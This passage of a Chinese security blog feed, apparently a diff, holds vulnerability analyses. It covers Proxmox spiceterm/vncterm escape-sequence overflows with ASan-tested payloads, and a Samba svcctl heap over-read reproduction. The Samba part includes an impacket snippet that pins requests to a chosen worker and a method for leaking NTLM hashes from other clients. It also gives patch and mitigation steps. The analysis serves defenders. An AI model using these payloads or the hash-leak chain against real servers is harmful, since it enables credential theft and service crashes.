+</table>
+<p>也就是说  <code>n ∈ [0x80000000, 0xFFFFFFFF]</code>  时 c 落进  <code>[-2^31, -1]</code> ，偏移由  <code>c*8</code>  精确可控，往上能读到 2 GB 之外； <code>ESC[n@</code> （ICH）走的是同一套  <code>c</code> ，只是换成写。 <code>2147483742</code>  那个边界挺有意思：差 1 就完全没有反应。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797980187377-6stv1-fig4_param_map.png?v=2" alt="CSI 参数 n 与 int32 c 的实测映射，边界在 2147483742" /></p>
+<p>再看滚动。 <code>spiceterm_scroll_up()</code>  的限幅写的是  <code>if ((top + lines) &gt;= bottom) lines = bottom - top - 1;</code> ，注释里说的  <code>top</code>  来自  <code>ESC[5;20r</code>  设的滚动区。 <code>lines</code>  取  <code>2147483647</code>  时  <code>5 + lines</code>  溢出成负数，判断漏过，巨大的  <code>lines</code>  过了后面的  <code>lines &lt; 1</code>  检查，清行循环算出的  <code>(y_base + bottom - i) % total_height</code>  变成负行号，一路往  <code>cells</code>  前面写：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ ./h_vuln csi $&#x27;\x1b[5;20r\x1b[2147483647S&#x27;</span><br><span class="line">WRITE of size 4 at 0x7f569d42351c thread T0</span><br><span class="line">    #0 spiceterm_scroll_up spiceterm.c:292</span><br><span class="line">    #1 spiceterm_putchar spiceterm.c:981</span><br><span class="line">0x7f569d42351c is located 740 bytes before 372000-byte region</span><br></pre></td></tr></table></figure>
+<p>还有那个「参数个数」： <code>ESC[</code>  后接 300 个  <code>;</code>  再接  <code>m</code> ， <code>esc_buf[i]</code>  就被读到 1280 字节的  <code>spiceTerm</code>  结构体末尾之外（结构体  <code>g_malloc0</code>  出来的正好 1280 字节）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">READ of size 4 at 0x51a000000b80 thread T0</span><br><span class="line">    #0 spiceterm_csi_m spiceterm.c:411</span><br><span class="line">0x51a000000b80 is located 0 bytes after 1280-byte region</span><br></pre></td></tr></table></figure>
+<p>这类参数在 3.4.3 里全被  <code>MIN(v, 0xffff)</code>  和  <code>esc_count &lt; MAX_ESC_PARAMS</code>  拦住，三个 payload 重跑都是 0 条 ASan 报告。顺便一提，发行版的 changelog 里也写了  <code>vncterm</code>  的对应修复（CVE-2026-157310）， <code>vncterm.c</code>  里同样的  <code>esc_count++</code>  和  <code>* 10 + ch - '0'</code>  被同样的方式改掉，还带了同一系列里 CJK 宽字符、组合字符的越界修复（ <code>wcwidth()==0</code>  时  <code>cx-1</code>  在列 0 会退到 cells 之前）。</p>
+<h2 id="最便宜的一洞ich-的-off-by-one普通行编辑就会踩"><a class="anchor" href="#最便宜的一洞ich-的-off-by-one普通行编辑就会踩">#</a> 最便宜的一洞：ICH 的 off-by-one，普通行编辑就会踩</h2>
+<p><code>aaf958b</code>  修的是  <code>ESC[n@</code>  的循环起点： <code>x = width - c</code>  却写到  <code>x + c</code> ，第一次迭代就写到了  <code>width</code>  这一列。平时只是把下一行第一个 cell 盖掉，看不出动静；但光标走到 scrollback 环的最后一行时（ <code>y_base + cy == total_height - 1</code> ，默认几何下每 475 次换行出现一次），那一下正好落在  <code>cells</code>  的最后一格之后 8 字节：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">cx=0 cy=24 y_base=475 total_height=500 width=93  ring_row=499</span><br><span class="line">cells alloc = 372000 bytes, cells[last] index = 46499</span><br><span class="line">==...==ERROR: AddressSanitizer: heap-buffer-overflow</span><br><span class="line">WRITE of size 8 at 0x7f99eca87520 thread T0</span><br><span class="line">    #0 spiceterm_putchar spiceterm.c:1041</span><br><span class="line">0x7f99eca87520 is located 0 bytes after 372000-byte region</span><br></pre></td></tr></table></figure>
+<p>写进去的值不是常量： <code>*dst = *src</code> ， <code>src</code>  是同行最后一格，里面的字符和 8 bit 属性都来自控制台输出。提交信息里那句「Shells emit ICH during normal line editing, so no hostile input is required to hit this」不是客套 —— 这条不需要恶意 guest，宿主机上一位管理员正常在 shell 里按 Tab / 改行都有可能撞上。</p>
+<h2 id="版本矩阵"><a class="anchor" href="#版本矩阵">#</a> 版本矩阵</h2>
+<p>同一份 harness，分别链 3.4.2 基线（ <code>ed0cf40</code> ）和 3.4.3（ <code>e67ba3d</code> ），每个 payload 都是真跑一遍看 ASan 有没有报：</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797980183552-t1sg7-fig3_matrix.png?v=2" alt="3.4.2 与 3.4.3 的版本矩阵：同一 harness 真跑的结果" /></p>
+<table>
+<thead>
+<tr>
+<th>payload</th>
+<th>3.4.2</th>
+<th>3.4.3</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>ESC[1@</code>  最后一行</td>
+<td>HEAP WRITE +8B</td>
+<td>clean</td>
+</tr>
+<tr>
+<td><code>ESC[4294967200P</code></td>
+<td>HEAP READ -768B</td>
+<td>clean</td>
+</tr>
+<tr>
+<td><code>ESC[5;20r ESC[2147483647S</code></td>
+<td>HEAP WRITE -740B</td>
+<td>clean</td>
+</tr>
+<tr>
+<td><code>ESC[</code>  + 300  <code>;</code>  +  <code>m</code></td>
+<td>HEAP READ struct 末尾</td>
+<td>clean</td>
+</tr>
+<tr>
+<td>MONITORS_CONFIG 524288×52432</td>
+<td>SIGSEGV</td>
+<td>clean</td>
+</tr>
+<tr>
+<td>MONITORS_CONFIG 1048576×65552</td>
+<td>calloc NULL → SEGV</td>
+<td>clean</td>
+</tr>
+</tbody>
+</table>
+<h2 id="修完之后挖到两个补丁自己的副作用"><a class="anchor" href="#修完之后挖到两个补丁自己的副作用">#</a> 修完之后：挖到两个补丁自己的副作用</h2>
+<p>:::warning 这两个点不在公开分析里<br />
+下面两条是我对 3.4.3 源码做 harness 时发现的补丁副作用：一个会让剪贴板通道在会话内永久失效，另一个把单次粘贴上限砍到 2028 字节。前者已经用真实  <code>input.c</code>  跑通，后者是按协议常量推的边界。<br />
+:::</p>
+<p><code>049834f</code>  的立场是「不分片重组了，跨 chunk 的消息直接跳过」。它引入了  <code>static uint32_t msg_pending[VDP_END_PORT]</code> ：收到  <code>msg-&gt;size &gt; avail</code>  就把差值记进去，后续 chunk 从  <code>pending</code>  里扣，直到扣完再接收新消息头。问题是  <code>msg-&gt;size</code>  是客户端给的 32 位，没做上限校验 —— 客户端发一个  <code>msg-&gt;size = 0xFFFFFF00</code> 、只有 20 字节头的  <code>VD_AGENT_CLIPBOARD</code> ， <code>pending</code>  就变成 4,294,967,040，后面这个端口上的所有 agent 消息都会被  <code>if (*pending)</code>  分支吞掉。我在  <code>vmc_write()</code>  里加了行打印，用真实的 3.4.3  <code>input.c</code>  验证：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[dbg] dispatch type=4 size=16        &lt;- 先来一条正常剪贴板，会被分发</span><br><span class="line">[dbg] pending=4294967040, chunk swallowed   &lt;- 伪造消息之后，正常消息被吞</span><br></pre></td></tr></table></figure>
+<p>影响是有边界的：剪贴板（粘贴 / 复制）这个会话里就哑了，直到控制台会话结束重建进程；不会崩、也不会越界。但一个  <code>VM.Console</code>  用户在自己的会话里能稳定复现，算是一个小的功能型 DoS。</p>
+<p>第二个是纯边界算术。chunk 一条  <code>VDIChunkHeader</code>  + 最多  <code>VD_AGENT_MAX_DATA_SIZE</code> （2048）字节， <code>VDAgentMessage</code>  本身 20 字节， <code>avail</code>  最大 2048-20 = 2028。所以 3.4.3 之后，<strong>一次剪贴板粘贴只要超过 2028 字节就会被静默丢弃</strong>（旧版则是走到  <code>g_assert</code>  直接把进程带崩）。修 CVE-2026-157313 顺手把大段粘贴功能关掉了 —— 这两个点我没在公开分析里见过，算是给 Proxmox 报备 / 或后续补丁的素材。</p>
+<h2 id="收尾怎么查-怎么挡"><a class="anchor" href="#收尾怎么查-怎么挡">#</a> 收尾：怎么查、怎么挡</h2>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 看版本：&lt; 3.4.3 / &lt; 1.9.3 就是没修</span></span><br><span class="line">dpkg-query -W -f=<span class="string">&#x27;$&#123;Package&#125; $&#123;Version&#125;\n&#x27;</span> spiceterm vncterm</span><br><span class="line">apt update &amp;&amp; apt install --only-upgrade spiceterm vncterm</span><br><span class="line"><span class="comment"># 有崩溃痕迹的先看看内核日志</span></span><br><span class="line">dmesg | grep -iE <span class="string">&#x27;spiceterm|vncterm&#x27;</span> | tail</span><br></pre></td></tr></table></figure>
+<p>PVE 9（trixie）直接拿 3.4.3 / 1.9.3；PVE 8（bookworm）在 12 月 22 日当天还能查到只到 spiceterm 3.3.1 /vncterm 1.8.2 的包，升级完用上面两行确认。这次五个洞的门槛都低得离谱： <code>PVEVMUser</code>  自带  <code>VM.Console</code> ，能开控制台就能发  <code>VD_AGENT_MONITORS_CONFIG</code> ；而 CSI 那两条，甚至只要某个容器 / 虚拟机能往自己的 console 打字，或者管理员打开一个不可信容器的 noVNC/SPICE 控制台，root 进程就吃到了那串字节。</p>
+<p>时间线也顺一下：12 月 18 日 18:01（+0100）一连串 8 个提交推到 spiceterm.git，同日 vncterm 跟了同套修复；12 月 22 日上午升版本号 3.4.3 / 1.9.3，随后 PSA-2026-00144-1 与 5 个 CVE 一起公开。补丁 git 里都带着完整的理由、复现片段和签名，属于「被修明白了」的那种洞，值得对着 diff 自己重放一遍。</p>
+<p>:::success 复核清单</p>
+<ol>
+<li><code>dpkg-query -W spiceterm vncterm</code>  确认 ≥ 3.4.3 / ≥ 1.9.3；2. 重跑上面 4 个 ASan payload 应为 0 条报告；3. 任何仍暴露  <code>VM.Console</code>  的普通用户，都按能碰宿主机 root 的权限来审。<br />
+:::</li>
+</ol>
+<hr />
+<p>参考与延伸：</p>
+<ul>
+<li>Proxmox advisory PSA-2026-00144-1（2026-12-22）</li>
+<li><code>git.proxmox.com/git/spiceterm.git</code> ： <code>4b24206</code> 、 <code>aaf958b</code> 、 <code>cd1c5ca</code> 、 <code>1a4035c</code> 、 <code>049834f</code></li>
+<li><code>git.proxmox.com/git/vncterm.git</code> ： <code>7a23095</code> 、 <code>f68a493</code> 、 <code>49aae23</code> 、 <code>9c736e2</code> 、 <code>c105e59</code></li>
+<li>CVE-2026-157312 / 157311 / 157310 / 157313 / 157866</li>
+</ul>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>Proxmox</tag>
+        <tag>spiceterm</tag>
+        <tag>CVE-2026-157312</tag>
+        <tag>CVE-2026-157311</tag>
+        <tag>CVE-2026-157310</tag>
+        <tag>整数溢出</tag>
+        <tag>ASan</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Samba CVE-2026-125632 复现：36 字节的 blob，8156 字节的堆</title>
+    <url>/2026/12/22/samba-cve-2026-125632-svcctl-heap-lab/</url>
+    <content><![CDATA[<h2 id="samba-cve-2026-125632-复现36-字节的-blob8156-字节的堆"><a class="anchor" href="#samba-cve-2026-125632-复现36-字节的-blob8156-字节的堆">#</a> Samba CVE-2026-125632 复现：36 字节的 blob，8156 字节的堆</h2>
+<p>12 月 17 日 Samba 的月度安全更新一口气修了 15 个洞，里面最扎眼的是 CVE-2026-125632（CVSS 9.8）：匿名连上 IPC$、开一个 svcctl 管道、对任意一个服务发一条 QueryServiceStatusEx，就能把 rpcd_classic（root 跑的）进程堆里的 8 KiB 原样拖回来，影响 3.4.0 到 4.25.3。我把它当成一道家庭作业：不抄公开 PoC 的代码，自己写最小客户端，在只绑 loopback 的 netns 里把 Debian 13 的两个 samba 编译版本（4.22.11+dfsg-0+deb13u1 漏洞版，和修好的 u3）对着跑，把 offered 边界、worker 调度和泄露窗口从头摸了一遍。</p>
+<p>底下全部是这轮实验室里的真实输出和数字：同一条  <code>offered=8192, info_level=0, service=Spooler</code>  的请求，u1 三连回包，结构后 5090~5095 字节非零，VERDICT LEAK；u3 两次都是 0 字节非零，VERDICT ZEROED。中间还踩到了三个公开分析里没写过的边角。</p>
+<a id="more"></a>
+<h2 id="根因指针被换小长度没跟着缩"><a class="anchor" href="#根因指针被换小长度没跟着缩">#</a> 根因：指针被换小，长度没跟着缩</h2>
+<p>把两个版本的  <code>_svcctl_QueryServiceStatusEx()</code>  摆在一起，基本一眼看完。左边是 4.22.11，右边是 4.25.4：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* source3/rpc_server/svcctl/srv_svcctl_nt.c  ——  4.22.11 漏洞版 */</span></span><br><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">SERVICE_STATUS_PROCESS</span> <span class="title">svc_stat_proc</span>;</span>      <span class="comment">/* 没清零 */</span></span><br><span class="line">DATA_BLOB blob;</span><br><span class="line">...</span><br><span class="line">ndr_push_struct_blob(&amp;blob, p-&gt;mem_ctx, &amp;svc_stat_proc,</span><br><span class="line">                     (<span class="keyword">ndr_push_flags_fn_t</span>)ndr_push_SERVICE_STATUS_PROCESS);</span><br><span class="line">                                              <span class="comment">/* blob.length == 36 */</span></span><br><span class="line">r-&gt;out.buffer = blob.data;                    <span class="comment">/* ← 指针整个被换掉 */</span></span><br><span class="line">buffer_size = <span class="keyword">sizeof</span>(struct SERVICE_STATUS_PROCESS);   <span class="comment">/* 36 */</span></span><br><span class="line">...</span><br><span class="line">buffer_size += buffer_size % <span class="number">4</span>;</span><br><span class="line">*r-&gt;out.needed = (buffer_size &gt; r-&gt;in.offered) ? buffer_size : r-&gt;in.offered;</span><br><span class="line"><span class="keyword">if</span> (buffer_size &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="keyword">return</span> WERR_OK;</span><br></pre></td></tr></table></figure>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">/* 4.25.4 修复版 —— 关键的几行 */</span></span><br><span class="line">DATA_BLOB blob = &#123;&#125;;</span><br><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">SERVICE_STATUS_PROCESS</span> <span class="title">svc_stat_proc</span> = &#123;</span>&#125;;</span><br><span class="line">...</span><br><span class="line">buffer_size = blob.length;</span><br><span class="line">*r-&gt;out.needed = (buffer_size &gt; r-&gt;in.offered) ? buffer_size : r-&gt;in.offered;</span><br><span class="line"><span class="keyword">if</span> (buffer_size &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="keyword">if</span> (blob.length &gt; r-&gt;in.offered) <span class="keyword">return</span> WERR_INSUFFICIENT_BUFFER;</span><br><span class="line"><span class="built_in">memcpy</span>(r-&gt;out.buffer, blob.data, blob.length);</span><br><span class="line">data_blob_free(&amp;blob);</span><br></pre></td></tr></table></figure>
+<p>看懂这两段只要知道三件事：</p>
+<ol>
+<li>生成的 NDR 服务端 stub 在调 handler 之前，早就按  <code>r-&gt;in.offered</code>  分配好了  <code>r-&gt;out.buffer</code> （而且是清零的，后面有实测证据）。</li>
+<li>handler 把这个  <code>r-&gt;out.buffer</code>  从 8192 字节的大缓冲改指成了 36 字节的 NDR blob，同时把  <code>*r-&gt;out.needed</code>  设成  <code>max(36, offered) = offered</code> 。</li>
+<li>序列化回包时，marshaller 照着  <code>needed</code>  从  <code>r-&gt;out.buffer</code>  读  <code>offered</code>  字节：前 36 字节是真数据，后面 8156 字节就是这块 blob 之后的堆里有什么读什么。</li>
+</ol>
+<p>所以它不太像 &quot;忘了清空输出缓冲&quot; 那种老掉牙的 uninitialized memory，而是指针被换小以后长度没跟着缩，属于指针 / 长度脱钩。图 1 画了这条链路。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976755844-dg089-blog_4hao_fig1_pointer_swap.png?v=2" alt="svcctl QueryServiceStatusEx 指针替换导致 8156 字节越界读" /></p>
+<h2 id="offered-边界第一个泄露字节在-offset-39"><a class="anchor" href="#offered-边界第一个泄露字节在-offset-39">#</a> offered 边界：第一个泄露字节在 offset 39</h2>
+<p>为了把 &quot;能漏多少&quot; 画成曲线，我把 offered 从 0 扫到 9000，每个尺寸取一次非零字节数（Spooler 和 NETLOGON 两个服务都测了，走向一致）。</p>
+<table>
+<thead>
+<tr>
+<th style="text-align:right">offered</th>
+<th style="text-align:right">返回长度</th>
+<th>werr</th>
+<th style="text-align:right">36 B 之后非零字节（Spooler）</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align:right">0 / 1 / 35</td>
+<td style="text-align:right">0 / 1 / 35</td>
+<td>0x7a WERR_INSUFFICIENT_BUFFER</td>
+<td style="text-align:right">0</td>
+</tr>
+<tr>
+<td style="text-align:right">36</td>
+<td style="text-align:right">36</td>
+<td>0</td>
+<td style="text-align:right">0</td>
+</tr>
+<tr>
+<td style="text-align:right">37</td>
+<td style="text-align:right">37</td>
+<td>0</td>
+<td style="text-align:right">0</td>
+</tr>
+<tr>
+<td style="text-align:right">40</td>
+<td style="text-align:right">40</td>
+<td>0</td>
+<td style="text-align:right">1</td>
+</tr>
+<tr>
+<td style="text-align:right">44</td>
+<td style="text-align:right">44</td>
+<td>0</td>
+<td style="text-align:right">2</td>
+</tr>
+<tr>
+<td style="text-align:right">48</td>
+<td style="text-align:right">48</td>
+<td>0</td>
+<td style="text-align:right">4</td>
+</tr>
+<tr>
+<td style="text-align:right">64</td>
+<td style="text-align:right">64</td>
+<td>0</td>
+<td style="text-align:right">10</td>
+</tr>
+<tr>
+<td style="text-align:right">128</td>
+<td style="text-align:right">128</td>
+<td>0</td>
+<td style="text-align:right">15</td>
+</tr>
+<tr>
+<td style="text-align:right">256</td>
+<td style="text-align:right">256</td>
+<td>0</td>
+<td style="text-align:right">38</td>
+</tr>
+<tr>
+<td style="text-align:right">512</td>
+<td style="text-align:right">512</td>
+<td>0</td>
+<td style="text-align:right">258</td>
+</tr>
+<tr>
+<td style="text-align:right">1024</td>
+<td style="text-align:right">1024</td>
+<td>0</td>
+<td style="text-align:right">737</td>
+</tr>
+<tr>
+<td style="text-align:right">2048</td>
+<td style="text-align:right">2048</td>
+<td>0</td>
+<td style="text-align:right">343</td>
+</tr>
+<tr>
+<td style="text-align:right">4096</td>
+<td style="text-align:right">4096</td>
+<td>0</td>
+<td style="text-align:right">597</td>
+</tr>
+<tr>
+<td style="text-align:right">8192</td>
+<td style="text-align:right">8192</td>
+<td>0</td>
+<td style="text-align:right">599</td>
+</tr>
+<tr>
+<td style="text-align:right">8193</td>
+<td style="text-align:right">—</td>
+<td>rpc_x_bad_stub_data</td>
+<td style="text-align:right">—</td>
+</tr>
+<tr>
+<td style="text-align:right">9000</td>
+<td style="text-align:right">—</td>
+<td>rpc_x_bad_stub_data</td>
+<td style="text-align:right">—</td>
+</tr>
+</tbody>
+</table>
+<p>（非零字节数每次采样会浮动，量级和趋势是稳的；比如 u1 第一次跑三连是 5095 / 5090 / 5090，上表是另一轮的近距离采样。）</p>
+<p>这张表有仨能直接拿去用的结论：</p>
+<ul>
+<li>上限是 8192。IDL 里的  <code>[range(0,8192)]</code>  范围检查拦下了 8193，想多要也没有。</li>
+<li>第一个泄露字节固定出现在 reply offset 39，不是 36：36 字节结构后面还隔着 3 个字节（talloc 的对齐尾巴），再往后才是下一块 chunk 的元数据。</li>
+<li>offered=37 的尾部永远是 0。这条可以直接坑人：只探 &quot;36+1&quot; 字节的检测脚本，在漏洞版上读到的回包跟修复版长一个样，会给你一个 &quot;已修复&quot; 的假阴性结论。要确认至少把 offered 打到 40，想看清堆内容就 8192。</li>
+</ul>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976760225-mmuia-blog_4hao_fig2_offered_bound.png?v=2" alt="offered 边界实测条形图" /></p>
+<h2 id="5-个-rpcd_classic-worker把泄露钉到指定进程"><a class="anchor" href="#5-个-rpcd_classic-worker把泄露钉到指定进程">#</a> 5 个 rpcd_classic worker：把泄露钉到指定进程</h2>
+<p>svcctl 的 RPC 不是 smbd 自己答的，samba-dcerpcd 会把管道转给一个叫 rpcd_classic 的远端 worker。这个 worker 是 root 跑的，而且默认不止一个：我这边（worker-group=1）起的是 5 个，worker-index 0~4。</p>
+<p>有意思的是 SERVICE_STATUS_PROCESS 里本来就有  <code>process_id</code>  字段（offset 28），handler 里是  <code>svc_stat_proc.process_id = getpid()</code>  填的。每一条回包都自带 worker 的 PID，不用猜：</p>
+<table>
+<thead>
+<tr>
+<th>连接</th>
+<th>assoc_group</th>
+<th style="text-align:right">泄露里的 pid</th>
+<th style="text-align:right">worker-index</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>conn0</td>
+<td>0xa610</td>
+<td style="text-align:right">739535</td>
+<td style="text-align:right">0</td>
+</tr>
+<tr>
+<td>conn1</td>
+<td>0x14d3b</td>
+<td style="text-align:right">739621</td>
+<td style="text-align:right">1</td>
+</tr>
+<tr>
+<td>conn2</td>
+<td>0x27014</td>
+<td style="text-align:right">739624</td>
+<td style="text-align:right">2</td>
+</tr>
+<tr>
+<td>conn3</td>
+<td>0x3da01</td>
+<td style="text-align:right">739627</td>
+<td style="text-align:right">3</td>
+</tr>
+<tr>
+<td>conn4</td>
+<td>0x48901</td>
+<td style="text-align:right">739630</td>
+<td style="text-align:right">4</td>
+</tr>
+<tr>
+<td>conn5</td>
+<td>0xc429</td>
+<td style="text-align:right">739535</td>
+<td style="text-align:right">0</td>
+</tr>
+</tbody>
+</table>
+<p>6 条连接落在 5 个 worker 上，第 6 条绕回了 worker0。DCE/RPC 的 bind 里带一个  <code>assoc_group</code> ，同一个 association group 的 bind 会被 dcerpcd 派给同一个 worker。所以把别人正在用的 assoc_group 写进自己的 bind，你俩就落在同一个进程的堆上。我实测了一把：conn1 的 group 是 0xff94，新开一条 bind 强行也用 0xff94，拿到的 pid=743839，跟 conn1 一模一样。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 让 bind 带上指定的 assoc_group（impacket 默认填 0，填 0 就等 dcerpcd 随便分）</span></span><br><span class="line"><span class="keyword">import</span> impacket.dcerpc.v5.rpcrt <span class="keyword">as</span> rpcrt</span><br><span class="line"></span><br><span class="line">_OrigBind = rpcrt.MSRPCBind</span><br><span class="line"></span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">_Bind</span>(<span class="params">_OrigBind</span>):</span></span><br><span class="line">    <span class="function"><span class="keyword">def</span> <span class="title">__init__</span>(<span class="params">self, data=None, alignment=<span class="number">0</span></span>):</span></span><br><span class="line">        super().__init__(data, alignment)</span><br><span class="line">        <span class="keyword">if</span> data <span class="keyword">is</span> <span class="literal">None</span> <span class="keyword">and</span> FORCE_GROUP:      <span class="comment"># 想钉的 assoc_group</span></span><br><span class="line">            self[<span class="string">&quot;assoc_group&quot;</span>] = FORCE_GROUP</span><br><span class="line"></span><br><span class="line">rpcrt.MSRPCBind = _Bind</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976765525-ec613-blog_4hao_fig3_workers_marke.png?v=2" alt="5 个 rpcd_classic worker 与 assoc_group 钉选" /></p>
+<h2 id="三条公开分析里没写的新发现"><a class="anchor" href="#三条公开分析里没写的新发现">#</a> 三条公开分析里没写的新发现</h2>
+<h3 id="一-跨客户端种字泄露窗口就是被复用的-talloc-片"><a class="anchor" href="#一-跨客户端种字泄露窗口就是被复用的-talloc-片">#</a> 一、跨客户端 &quot;种字&quot;：泄露窗口就是被复用的 talloc 片</h3>
+<p>advisory 里只用一句 &quot;包含其他客户端的会话数据&quot; 带过，读起来像是碰运气。我做了个受控实验：客户端 A 是匿名连接（泄露者），客户端 B 钉到同一个 worker 上，只干一件事 —— 拿一个长名字去  <code>OpenServiceW</code> （ <code>MARKER_LEAK_9f3c2a</code> ，服务当然不存在，返回 ERROR_SERVICE_DOES_NOT_EXIST）。然后 A 连打 12 条泄露：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">iter 0   nz 1933   utf16 132</span><br><span class="line">iter 1   nz 1930   utf16 132</span><br><span class="line">iter 2   nz 1950   utf16 132</span><br><span class="line">...</span><br><span class="line">iter 11  nz 1219   utf16 132</span><br></pre></td></tr></table></figure>
+<p>12 次里有 12 次，B 的服务名都躺在 A 的回包 offset 132 上（UTF-16LE）。换一轮、换 worker 位置会漂（见过一次是从第 4 次泄露起出现在 4770，还是 ASCII 形态），说明这块窗口是  <code>p-&gt;mem_ctx</code>  这个 talloc pool 被上一个请求复用后的残片，而不是随机地址。这也解释了下面那件事为什么会翻车。</p>
+<p>顺带一提，这一个 8192 字节回包里数到 107 个 8 字节对齐的指针：0x55/0x56/0x57 开头的指向堆，0x7f 开头的指向 libndr 那些库，ASLR 一圈都不用绕；还有整段  <code>/etc/passwd</code>  文本，因为 getpwnam 的缓冲也在这堆里。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976770314-3s01g-blog_4hao_fig4_leak_contents.png?v=2" alt="一个 8192 字节回包里能读到什么" /></p>
+<h3 id="二-条件性负样本只钉一个-assoc_group-的-75-条-0-命中"><a class="anchor" href="#二-条件性负样本只钉一个-assoc_group-的-75-条-0-命中">#</a> 二、条件性负样本：只钉一个 assoc_group 的 75 条 0 命中</h3>
+<p>公开 PoC 里最 dirty 的一招是 &quot;先拿错误口令对目标账号做一次 NTLM RPC bind（口令错不要紧，认证路径会把账号的 NTOWF 读进 worker 的堆），然后对泄露结果做 diff&quot;。我照这个思路试了一遍：先算出 u1 的 NTOWF（取前 4 字节  <code>0xdc901b4d</code>  做精确比对，其余略），钉在同一个 assoc_group 上做了 25 次错误口令的 NTLM bind，每次之后打 3 条泄露 ——75 条里一次都没捞到那 16 字节。</p>
+<p>但这是个条件性负样本，不能读成 &quot;链不成立&quot;：25 次 prime 和紧随的 3 条泄露全在同一个 assoc_group 里，等于只盯着一个 rpcd_classic worker 的堆，采样窗口就只有那么几条连接。后续把采样扩成跨 worker 的轮询就复现了：3 条连接分别被 assoc_group 钉到 3 个不同的 rpcd_classic worker，对它们轮询，第 0~3 轮就拿到了 NTOWF，三次偏移分别是 2099、5651、7299。</p>
+<p>所以 &quot;错口令 NTLM bind → NTOWF 进 worker 堆 → 同 worker 的 svcctl over-read 把它读出来&quot; 这条链在 4.22.11 上是成立的。在 Debian 13 上跟着测的朋友如果 0 命中，先确认你的泄露连接有没有和 prime 落进同一个 worker，别把采样假阴性写成 &quot;已修复&quot;。</p>
+<p>顺手把另外两条路也堵死了，一并记下来：</p>
+<ul>
+<li><code>info_level</code>  传 1 / 2 / 0xffffffff：服务端返回  <code>WERR_INVALID_LEVEL</code> （0x7c），8192 字节回包全是零 ——stub 那边本来就是 talloc_zero 出来的，没有第二条变体。</li>
+<li>想捞别人的 session_key：试了客户端 u2 走 NTLM bind 之后搜它的 16 字节 session key（ <code>57676b76536b453873345353306d7377</code> ），30 条泄露 0 命中；而且挂上 u2 之后第一条泄露的非零字节从 4000+ 掉到 37，认证路径会重置这块 pool，想捞得挑别的时间窗。</li>
+</ul>
+<h3 id="三-高-debug-level-下一个包把-worker-打死sigsegv-in-ndr_print_array_uint8"><a class="anchor" href="#三-高-debug-level-下一个包把-worker-打死sigsegv-in-ndr_print_array_uint8">#</a> 三、高 debug level 下，一个包把 worker 打死（SIGSEGV in ndr_print_array_uint8）</h3>
+<p>这条是意外。我把  <code>smb.conf</code>  的 log level 开到 10 排查别的东西，接着打了十几次 8192 的请求，然后 rpcd_classic 挂了一个：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">rpcd_classic[739535]: INTERNAL ERROR: Signal 11: Segmentation fault in rpcd_classic pid 739535 (4.22.11-Debian-4.22.11+dfsg-0+deb13u1)</span><br><span class="line">BACKTRACE: 24 stack frames</span><br><span class="line">  #4 libndr.so.6(ndr_print_array_uint8+0xb2)</span><br><span class="line">  #5 libndr-standard.so.0(ndr_print_svcctl_QueryServiceStatusEx+0x12d)</span><br><span class="line">  #6 libndr.so.6(ndr_print_function_debug+0x68)</span><br><span class="line">  #7 rpcd_classic(svcctl__op_reply+0x2e10)</span><br></pre></td></tr></table></figure>
+<p>原因是服务端 stub 在序列化回包前，会按 debug 级别用  <code>ndr_print_*</code>  把整个 out 结构打一遍；它照  <code>needed</code> （8192）去走那个 36 字节的 blob，走到底踩进没映射的页。我回头用 log level 0/1/2/3 各打了 5 发 8192 的泄露，都没崩 —— 所以这是 &quot;开了高 debug 的机器&quot; 才有的额外暴击，而且一次 SIGSEGV 会把同一个 worker 上所有客户端的连接一起带走。对外服务的 samba 别长期挂着 log level 10 排障就对了。</p>
+<h2 id="怎么修-怎么查"><a class="anchor" href="#怎么修-怎么查">#</a> 怎么修、怎么查</h2>
+<p>修复版本：Samba 4.25.4 / 4.24.11 / 4.23.15，Debian 已经回移到 4.22.11+dfsg-0+deb13u3（我们实测该版本全矩阵 0 泄露）。补丁做的事情： <code>buffer_size = blob.length</code> ，补  <code>blob.length &gt; r-&gt;in.offered</code>  的边界检查，再把 blob  <code>memcpy</code>  进 stub 分配好的 8192 字节缓冲里，顺带把  <code>svc_stat_proc = &#123;&#125;</code>  的初始化也补了。</p>
+<div class="note warning">
+<p><strong>缓解与自查</strong></p>
+<ul>
+<li>不能立刻升级的话， <code>restrict anonymous = 2</code>  能断掉匿名这条路（匿名打印 / 匿名共享会一起受影响），advisory 也是这么建议的。</li>
+<li>自查别只发 offered=36 的请求，那玩意儿在漏洞版上也返回全零；至少看到 offered=40 出现非零才算数。比较稳的办法是打 8192 看尾部非零字节。</li>
+<li>默认 log level 下这几条匿名 svcctl 请求不留什么痕迹（我们 log level 0~3 全程无感），要审计得自己上 full_audit 或者抓 IPC$ 的匿名会话。</li>
+</ul>
+</div>
+<div class="note info">
+<p><strong>复现清单</strong></p>
+<ol>
